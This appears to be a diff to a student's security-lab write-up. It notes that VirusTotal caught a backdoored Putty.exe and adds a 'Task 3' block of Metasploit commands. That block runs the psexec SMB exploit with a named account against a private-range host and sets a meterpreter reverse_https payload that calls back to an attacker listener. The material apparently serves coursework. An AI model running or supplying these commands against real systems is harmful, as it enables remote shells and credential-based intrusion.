@@ -120,3 +120,19 @@ It could contain a trojan or other malware which could infect your machine or th
 <img width="776" height="350" alt="image" src="https://github.com/user-attachments/assets/a5fce853-2187-4836-9b65-8c726183dc4c" />
 
 I decided to run the malicious Putty.exe file through virustotal.com to see if it would see the backdoor trojan, it did! Good Job Virus Total!!
+
+## Task 3
+
+```
+mfsconsole -q
+use exploit/windows/smb/psexec
+set RHOST 10.0.17.54
+set SMBUser champuser
+set SMBPASS <redacted>
+set PAYLOAD windows/x64/meterpreter/reverse_https
+set LHOST 10.0.17.36
+set LPORT 8010
+
+# maybe needed
+set SMB::ProtocolVersion 2
+```
